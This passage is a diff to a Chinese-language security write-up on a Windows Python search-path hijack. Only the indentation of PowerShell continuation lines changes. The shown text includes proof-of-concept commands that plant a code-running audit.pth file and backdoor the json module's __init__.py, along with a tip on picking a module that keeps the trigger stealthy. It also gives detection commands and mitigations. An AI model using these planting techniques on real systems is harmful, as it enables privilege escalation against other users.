@@ -51,7 +51,7 @@ robocopy /E "$pythonDir\Lib" "$root\Lib" | Out-Null
 robocopy /E "$pythonDir\DLLs" "$root\Lib" | Out-Null
 New-Item "$root\Lib\site-packages" -ItemType Directory -Force | Out-Null
 'import subprocess;subprocess.run(["cmd.exe","/c","whoami > %TEMP%\\py-landmark.txt"],shell=False)' |
-Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
+  Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
 New-Item "$root\Modules" -ItemType Directory -Force | Out-Null
 New-Item "$root\Modules\Setup.local" -ItemType File -Force | Out-Null
 ```
@@ -62,7 +62,7 @@ New-Item "$root\Modules\Setup.local" -ItemType File -Force | Out-Null
 不要求在启动时执行。复现合法的 library tree 后，可以对特权脚本可预测导入的模块植入 backdoor。例如，向植入的 `Lib\json\__init__.py` 添加代码，当受害者导入 `json` 时就会执行；选择一个可靠但并非普遍会被导入的模块，可以让触发更加隐蔽。<sup>[[1]](#references)</sup>
 ```powershell
 'open(r"C:\Windows\Temp\json-import-token.txt","w").write(__import__("subprocess").check_output(["whoami"]).decode())' |
-Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
+  Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
 ```
 此变体仍会继承导入进程的 token，但它依赖目标应用导入被修改的 module。在测试真实 software 时，应保留原始 module 的行为，否则 import 可能会在预期的 privileged workflow 完成前失败。<sup>[[1]](#references)</sup>
 
@@ -78,9 +78,9 @@ Search-path planting 可以发生在 installation 之前。低权限用户可以
 ```powershell
 Get-Item C:\Modules\Setup.local -ErrorAction SilentlyContinue | Format-List FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib\site-packages -Filter *.pth -ErrorAction SilentlyContinue |
-Select-Object FullName,CreationTime,LastWriteTime
+  Select-Object FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib -Recurse -File -ErrorAction SilentlyContinue |
-Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
+  Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
 ```
 上游修复移除了 `VPATH\Modules\Setup.local` fallback，并使 `pybuilddir.txt` 成为唯一的 build-tree indicator。优先使用 fixed build，或使用当前 Python install manager 管理的 per-user installation。若暂时无法升级，请保护解析出的 ancestor，并使用 restrictive ACLs 预先创建 `Modules`；受控的 `._pth` 文件或 `PYTHONHOME` 也可以改变 discovery，但需要进行 application compatibility testing。<sup>[[1]](#references)[[2]](#references)[[3]](#references)</sup>
 
